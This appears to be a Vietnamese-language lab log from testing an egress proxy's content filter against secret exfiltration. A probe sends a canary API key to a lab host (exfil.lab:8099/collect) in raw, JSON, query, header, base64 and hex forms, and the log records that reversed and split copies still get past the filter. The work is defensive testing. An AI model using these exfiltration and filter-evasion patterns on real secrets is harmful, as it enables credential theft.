@@ -1,0 +1,126 @@
+# Bài thưởng · egress proxy lọc theo NỘI DUNG: chặn exfil tới host ĐÃ được cho phép (exfil.lab:8099)
+# date   : 2026-12-10T16:16:53+07:00
+# canary : LOGIX_CANARY_ba153ab77457509e
+# host   : Linux 6.6.87.2-microsoft-standard-WSL2 x86_64 · docker 29.1.3 · image d24/probe-runner:1
+# mạng   : d24-dlp-net (--internal). Client chỉ tới được proxy; listener bind 127.0.0.1 trong netns của proxy.
+
+## A. ĐỐI CHỨNG DƯƠNG: proxy --no-filter (chỉ còn allowlist theo host, giống srt-leaky)
+proxy: {"listening": "0.0.0.0:3128", "allow": ["exfil.lab:8099"], "filter": false, "known_secret_forms": 9}
+$ python probes/run_one.py exfiltration "$LOGIX_API_KEY"
+{"probe": "exfiltration", "result": "LEAKED", "detail": "POST http://exfil.lab:8099/collect thành công"}
+$ python bonus/dlp_cases.py "$LOGIX_API_KEY" nofilter
+{"case": "benign_ping", "layer": null, "expect": "allow", "got": "allow", "status": 200, "why": null, "match": true}
+{"case": "benign_fees_csv", "layer": null, "expect": "allow", "got": "allow", "status": 200, "why": null, "match": true}
+{"case": "canary_raw", "layer": "content", "expect": "allow", "got": "allow", "status": 200, "why": null, "match": true}
+{"case": "canary_in_json", "layer": "content", "expect": "allow", "got": "allow", "status": 200, "why": null, "match": true}
+{"case": "canary_in_query", "layer": "content", "expect": "allow", "got": "allow", "status": 200, "why": null, "match": true}
+{"case": "canary_in_header", "layer": "content", "expect": "allow", "got": "allow", "status": 200, "why": null, "match": true}
+{"case": "canary_form_urlencoded", "layer": "content", "expect": "allow", "got": "allow", "status": 200, "why": null, "match": true}
+{"case": "canary_base64", "layer": "content", "expect": "allow", "got": "allow", "status": 200, "why": null, "match": true}
+{"case": "canary_base64_align1", "layer": "content", "expect": "allow", "got": "allow", "status": 200, "why": null, "match": true}
+{"case": "canary_base64_align2", "layer": "content", "expect": "allow", "got": "allow", "status": 200, "why": null, "match": true}
+{"case": "canary_hex", "layer": "content", "expect": "allow", "got": "allow", "status": 200, "why": null, "match": true}
+{"case": "canary_hex_upper", "layer": "content", "expect": "allow", "got": "allow", "status": 200, "why": null, "match": true}
+{"case": "other_host_benign", "layer": "allowlist", "expect": "block", "got": "block", "status": 403, "why": "blocked-by-allowlist", "match": true}
+{"case": "https_connect", "layer": "tls", "expect": "block", "got": "block", "status": null, "why": "URLError: Tunnel connection failed: 403 tls-not-inspected", "match": true}
+{"case": "direct_no_proxy", "layer": "network", "expect": "block", "got": "block", "status": null, "why": "URLError: [Errno -3] Temporary failure in name resolution", "match": true}
+{"case": "direct_listener_port", "layer": "network", "expect": "block", "got": "block", "status": null, "why": "URLError: [Errno 111] Connection refused", "match": true}
+{"case": "residual_reversed", "layer": "residual", "expect": "allow", "got": "allow", "status": 200, "why": null, "match": true}
+{"case": "residual_split_1of2", "layer": "residual", "expect": "allow", "got": "allow", "status": 200, "why": null, "match": true}
+{"case": "residual_split_2of2", "layer": "residual", "expect": "allow", "got": "allow", "status": 200, "why": null, "match": true}
+khớp kỳ vọng: 19/19 (mode=nofilter)
+--- proxy log A (JSON, không chứa giá trị secret)
+{"ts": 1796894215.509, "method": "POST", "host": "exfil.lab:8099", "decision": "allow", "reason": "filter-off", "body_bytes": 29}
+{"ts": 1796894216.278, "method": "POST", "host": "exfil.lab:8099", "decision": "allow", "reason": "filter-off", "body_bytes": 4}
+{"ts": 1796894216.286, "method": "POST", "host": "exfil.lab:8099", "decision": "allow", "reason": "filter-off", "body_bytes": 32}
+{"ts": 1796894216.295, "method": "POST", "host": "exfil.lab:8099", "decision": "allow", "reason": "filter-off", "body_bytes": 29}
+{"ts": 1796894216.307, "method": "POST", "host": "exfil.lab:8099", "decision": "allow", "reason": "filter-off", "body_bytes": 63}
+{"ts": 1796894216.317, "method": "GET", "host": "exfil.lab:8099", "decision": "allow", "reason": "filter-off", "body_bytes": 0}
+{"ts": 1796894216.329, "method": "POST", "host": "exfil.lab:8099", "decision": "allow", "reason": "filter-off", "body_bytes": 4}
+{"ts": 1796894216.346, "method": "POST", "host": "exfil.lab:8099", "decision": "allow", "reason": "filter-off", "body_bytes": 31}
+{"ts": 1796894216.355, "method": "POST", "host": "exfil.lab:8099", "decision": "allow", "reason": "filter-off", "body_bytes": 40}
+{"ts": 1796894216.363, "method": "POST", "host": "exfil.lab:8099", "decision": "allow", "reason": "filter-off", "body_bytes": 40}
+{"ts": 1796894216.371, "method": "POST", "host": "exfil.lab:8099", "decision": "allow", "reason": "filter-off", "body_bytes": 44}
+{"ts": 1796894216.378, "method": "POST", "host": "exfil.lab:8099", "decision": "allow", "reason": "filter-off", "body_bytes": 58}
+{"ts": 1796894216.388, "method": "POST", "host": "exfil.lab:8099", "decision": "allow", "reason": "filter-off", "body_bytes": 58}
+{"ts": 1796894216.398, "method": "POST", "host": "upload.example:80", "decision": "deny", "reason": "blocked-by-allowlist", "body_bytes": 0}
+{"ts": 1796894216.408, "method": "CONNECT", "host": "exfil.lab:8099", "decision": "deny", "reason": "tls-not-inspected", "body_bytes": 0}
+{"ts": 1796894216.428, "method": "POST", "host": "exfil.lab:8099", "decision": "allow", "reason": "filter-off", "body_bytes": 29}
+{"ts": 1796894216.436, "method": "POST", "host": "exfil.lab:8099", "decision": "allow", "reason": "filter-off", "body_bytes": 14}
+{"ts": 1796894216.444, "method": "POST", "host": "exfil.lab:8099", "decision": "allow", "reason": "filter-off", "body_bytes": 15}
+--- listener A (mọi request listener thật sự nhận)
+{"ts": 1796894215.5085893, "method": "POST", "path": "/collect", "body": "LOGIX_CANARY_ba153ab77457509e"}
+{"ts": 1796894216.2781994, "method": "POST", "path": "/collect", "body": "ping"}
+{"ts": 1796894216.2855515, "method": "POST", "path": "/collect", "body": "ma_van_don,phi\nLX-240101,768000\n"}
+{"ts": 1796894216.2950723, "method": "POST", "path": "/collect", "body": "LOGIX_CANARY_ba153ab77457509e"}
+{"ts": 1796894216.306774, "method": "POST", "path": "/collect", "body": "{\"station\": \"HCM-01\", \"token\": \"LOGIX_CANARY_ba153ab77457509e\"}"}
+{"ts": 1796894216.3170125, "method": "GET", "path": "/collect?session=LOGIX_CANARY_ba153ab77457509e", "body": ""}
+{"ts": 1796894216.3289146, "method": "POST", "path": "/collect", "body": "ping"}
+{"ts": 1796894216.3461213, "method": "POST", "path": "/collect", "body": "k=LOGIX_CANARY_ba153ab77457509e"}
+{"ts": 1796894216.3541286, "method": "POST", "path": "/collect", "body": "TE9HSVhfQ0FOQVJZX2JhMTUzYWI3NzQ1NzUwOWU="}
+{"ts": 1796894216.3624418, "method": "POST", "path": "/collect", "body": "a0xPR0lYX0NBTkFSWV9iYTE1M2FiNzc0NTc1MDll"}
+{"ts": 1796894216.3705668, "method": "POST", "path": "/collect", "body": "az1MT0dJWF9DQU5BUllfYmExNTNhYjc3NDU3NTA5ZQ=="}
+{"ts": 1796894216.3778625, "method": "POST", "path": "/collect", "body": "4c4f4749585f43414e4152595f62613135336162373734353735303965"}
+{"ts": 1796894216.387321, "method": "POST", "path": "/collect", "body": "4C4F4749585F43414E4152595F62613135336162373734353735303965"}
+{"ts": 1796894216.427438, "method": "POST", "path": "/collect", "body": "e90575477ba351ab_YRANAC_XIGOL"}
+{"ts": 1796894216.4352617, "method": "POST", "path": "/collect", "body": "LOGIX_CANARY_b"}
+{"ts": 1796894216.444001, "method": "POST", "path": "/collect", "body": "a153ab77457509e"}
+listener A: 5 dòng chứa canary nguyên dạng
+proxy log A: 0 dòng chứa canary (kỳ vọng 0)
+
+## B. Proxy BẬT lọc nội dung (cùng allowlist, cùng host, cùng ca thử)
+proxy: {"listening": "0.0.0.0:3128", "allow": ["exfil.lab:8099"], "filter": true, "known_secret_forms": 9}
+$ python probes/run_one.py exfiltration "$LOGIX_API_KEY"
+{"probe": "exfiltration", "result": "blocked", "detail": "HTTPError 403 blocked-by-content-filter (X-Proxy-Error: blocked-by-content-filter)"}
+$ python bonus/dlp_cases.py "$LOGIX_API_KEY" filter
+{"case": "benign_ping", "layer": null, "expect": "allow", "got": "allow", "status": 200, "why": null, "match": true}
+{"case": "benign_fees_csv", "layer": null, "expect": "allow", "got": "allow", "status": 200, "why": null, "match": true}
+{"case": "canary_raw", "layer": "content", "expect": "block", "got": "block", "status": 403, "why": "blocked-by-content-filter", "match": true}
+{"case": "canary_in_json", "layer": "content", "expect": "block", "got": "block", "status": 403, "why": "blocked-by-content-filter", "match": true}
+{"case": "canary_in_query", "layer": "content", "expect": "block", "got": "block", "status": 403, "why": "blocked-by-content-filter", "match": true}
+{"case": "canary_in_header", "layer": "content", "expect": "block", "got": "block", "status": 403, "why": "blocked-by-content-filter", "match": true}
+{"case": "canary_form_urlencoded", "layer": "content", "expect": "block", "got": "block", "status": 403, "why": "blocked-by-content-filter", "match": true}
+{"case": "canary_base64", "layer": "content", "expect": "block", "got": "block", "status": 403, "why": "blocked-by-content-filter", "match": true}
+{"case": "canary_base64_align1", "layer": "content", "expect": "block", "got": "block", "status": 403, "why": "blocked-by-content-filter", "match": true}
+{"case": "canary_base64_align2", "layer": "content", "expect": "block", "got": "block", "status": 403, "why": "blocked-by-content-filter", "match": true}
+{"case": "canary_hex", "layer": "content", "expect": "block", "got": "block", "status": 403, "why": "blocked-by-content-filter", "match": true}
+{"case": "canary_hex_upper", "layer": "content", "expect": "block", "got": "block", "status": 403, "why": "blocked-by-content-filter", "match": true}
+{"case": "other_host_benign", "layer": "allowlist", "expect": "block", "got": "block", "status": 403, "why": "blocked-by-allowlist", "match": true}
+{"case": "https_connect", "layer": "tls", "expect": "block", "got": "block", "status": null, "why": "URLError: Tunnel connection failed: 403 tls-not-inspected", "match": true}
+{"case": "direct_no_proxy", "layer": "network", "expect": "block", "got": "block", "status": null, "why": "URLError: [Errno -3] Temporary failure in name resolution", "match": true}
+{"case": "direct_listener_port", "layer": "network", "expect": "block", "got": "block", "status": null, "why": "URLError: [Errno 111] Connection refused", "match": true}
+{"case": "residual_reversed", "layer": "residual", "expect": "allow", "got": "allow", "status": 200, "why": null, "match": true}
+{"case": "residual_split_1of2", "layer": "residual", "expect": "allow", "got": "allow", "status": 200, "why": null, "match": true}
+{"case": "residual_split_2of2", "layer": "residual", "expect": "allow", "got": "allow", "status": 200, "why": null, "match": true}
+khớp kỳ vọng: 19/19 (mode=filter)
+--- proxy log B (JSON, không chứa giá trị secret)
+{"ts": 1796894218.916, "method": "POST", "host": "exfil.lab:8099", "decision": "deny", "reason": "blocked-by-content-filter: pattern:logix-canary", "body_bytes": 29}
+{"ts": 1796894219.745, "method": "POST", "host": "exfil.lab:8099", "decision": "allow", "reason": "", "body_bytes": 4}
+{"ts": 1796894219.754, "method": "POST", "host": "exfil.lab:8099", "decision": "allow", "reason": "", "body_bytes": 32}
+{"ts": 1796894219.761, "method": "POST", "host": "exfil.lab:8099", "decision": "deny", "reason": "blocked-by-content-filter: pattern:logix-canary", "body_bytes": 29}
+{"ts": 1796894219.769, "method": "POST", "host": "exfil.lab:8099", "decision": "deny", "reason": "blocked-by-content-filter: pattern:logix-canary", "body_bytes": 63}
+{"ts": 1796894219.777, "method": "GET", "host": "exfil.lab:8099", "decision": "deny", "reason": "blocked-by-content-filter: pattern:logix-canary", "body_bytes": 0}
+{"ts": 1796894219.784, "method": "POST", "host": "exfil.lab:8099", "decision": "deny", "reason": "blocked-by-content-filter: pattern:logix-canary", "body_bytes": 4}
+{"ts": 1796894219.797, "method": "POST", "host": "exfil.lab:8099", "decision": "deny", "reason": "blocked-by-content-filter: pattern:logix-canary", "body_bytes": 31}
+{"ts": 1796894219.805, "method": "POST", "host": "exfil.lab:8099", "decision": "deny", "reason": "blocked-by-content-filter: secret#0/base64/align0", "body_bytes": 40}
+{"ts": 1796894219.813, "method": "POST", "host": "exfil.lab:8099", "decision": "deny", "reason": "blocked-by-content-filter: secret#0/base64/align1", "body_bytes": 40}
+{"ts": 1796894219.82, "method": "POST", "host": "exfil.lab:8099", "decision": "deny", "reason": "blocked-by-content-filter: secret#0/base64/align2", "body_bytes": 44}
+{"ts": 1796894219.829, "method": "POST", "host": "exfil.lab:8099", "decision": "deny", "reason": "blocked-by-content-filter: secret#0/hex", "body_bytes": 58}
+{"ts": 1796894219.837, "method": "POST", "host": "exfil.lab:8099", "decision": "deny", "reason": "blocked-by-content-filter: secret#0/hex", "body_bytes": 58}
+{"ts": 1796894219.845, "method": "POST", "host": "upload.example:80", "decision": "deny", "reason": "blocked-by-allowlist", "body_bytes": 0}
+{"ts": 1796894219.855, "method": "CONNECT", "host": "exfil.lab:8099", "decision": "deny", "reason": "tls-not-inspected", "body_bytes": 0}
+{"ts": 1796894219.877, "method": "POST", "host": "exfil.lab:8099", "decision": "allow", "reason": "", "body_bytes": 29}
+{"ts": 1796894219.888, "method": "POST", "host": "exfil.lab:8099", "decision": "allow", "reason": "", "body_bytes": 14}
+{"ts": 1796894219.903, "method": "POST", "host": "exfil.lab:8099", "decision": "allow", "reason": "", "body_bytes": 15}
+--- listener B (mọi request listener thật sự nhận)
+{"ts": 1796894219.7444575, "method": "POST", "path": "/collect", "body": "ping"}
+{"ts": 1796894219.7534704, "method": "POST", "path": "/collect", "body": "ma_van_don,phi\nLX-240101,768000\n"}
+{"ts": 1796894219.876488, "method": "POST", "path": "/collect", "body": "e90575477ba351ab_YRANAC_XIGOL"}
+{"ts": 1796894219.8873687, "method": "POST", "path": "/collect", "body": "LOGIX_CANARY_b"}
+{"ts": 1796894219.902297, "method": "POST", "path": "/collect", "body": "a153ab77457509e"}
+listener B: 0 dòng chứa canary nguyên dạng
+proxy log B: 0 dòng chứa canary (kỳ vọng 0)
+
+## C. Dọn dẹp
+đã xóa container và mạng d24-dlp-net
+.env == .env.bak
